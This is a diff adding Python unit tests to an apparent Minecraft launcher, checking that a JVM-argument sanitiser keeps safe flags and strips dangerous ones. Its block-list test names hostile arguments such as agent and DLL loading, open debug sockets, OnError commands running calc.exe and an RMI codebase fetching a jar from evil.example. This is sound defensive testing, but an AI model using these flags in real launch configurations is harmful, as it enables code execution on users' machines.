@@ -55,6 +55,67 @@ class PresetsJvm(unittest.TestCase):
         self.assertGreaterEqual(len(lista), 2)
 
 
+class JvmArgsSeguros(unittest.TestCase):
+    def test_presets_pasan_intactos(self):
+        for mc in ("1.8.9", "1.20.1", "1.21.1"):
+            for preset in jvm.presets(mc):
+                self.assertEqual(jvm.limpiar_args(preset["texto"]), preset["texto"], preset["id"])
+
+    def test_conserva_flags_legitimos(self):
+        texto = ("-Xmx4G -Xms1G -XX:+UseG1GC -XX:MaxGCPauseMillis=50 "
+                 "-XX:+UseStringDeduplication -Dfile.encoding=UTF-8")
+        self.assertEqual(jvm.limpiar_args(texto), texto)
+        self.assertEqual(jvm.limpiar_args(""), "")
+        self.assertEqual(jvm.limpiar_args(None), "")
+
+    def test_bloquea_ejecucion_e_inyeccion(self):
+        malos = [
+            "-javaagent:C:\\evil.jar",
+            "-agentpath:C:\\evil.dll",
+            "-agentlib:jdwp=transport=dt_socket,server=y,suspend=n",
+            "-Xrunjdwp:transport=dt_socket,server=y",
+            "-Xbootclasspath/a:C:\\evil.jar",
+            "-cp",
+            "-classpath",
+            "-jar",
+            "@args.txt",
+            "-XX:OnError=calc.exe",
+            "-XX:OnOutOfMemoryError=cmd /c calc",
+            "-XX:CompileCommand=exec,C::x",
+            "-XX:+UnlockDiagnosticVMOptions",
+            "-XX:Flags=C:\\flags.txt",
+            "-XX:VMOptionsFile=C:\\opts.txt",
+            "-XX:ErrorFile=C:\\x.log",
+            "-Djava.library.path=C:\\evil",
+            "-Djava.home=C:\\fake",
+            "-Djava.system.class.loader=Evil",
+            "-Djava.rmi.server.codebase=http://evil.example/x.jar",
+            "calc.exe",
+            "-Xlog:gc",
+        ]
+        for malo in malos:
+            self.assertEqual(jvm.args_seguros(malo), [], malo)
+
+    def test_mezcla_solo_conserva_lo_seguro(self):
+        mezcla = ("-Xmx4G -javaagent:C:\\evil.jar -XX:+UseG1GC "
+                  "-XX:OnError=calc.exe -Dfile.encoding=UTF-8 -cp evil.jar")
+        self.assertEqual(
+            jvm.limpiar_args(mezcla),
+            "-Xmx4G -XX:+UseG1GC -Dfile.encoding=UTF-8",
+        )
+
+    def test_ajustar_instancia_guarda_solo_args_seguros(self):
+        from nucleo import instancias
+
+        with tempfile.TemporaryDirectory() as caja:
+            lib = instancias.Instancias(Path(caja))
+            inst = lib.crear("Segura", "1.21.1", mc="1.21.1")
+            guardada = lib.ajustar(inst["id"], {
+                "jvm_args": "-Xmx4G -javaagent:C:\\evil.jar -XX:OnError=calc.exe -XX:+UseG1GC",
+            })
+            self.assertEqual(guardada["jvm_args"], "-Xmx4G -XX:+UseG1GC")
+
+
 class RespaldoListarYRestaurar(unittest.TestCase):
     def setUp(self):
         self.tmp = Path(tempfile.mkdtemp(prefix="vespera-resp-"))
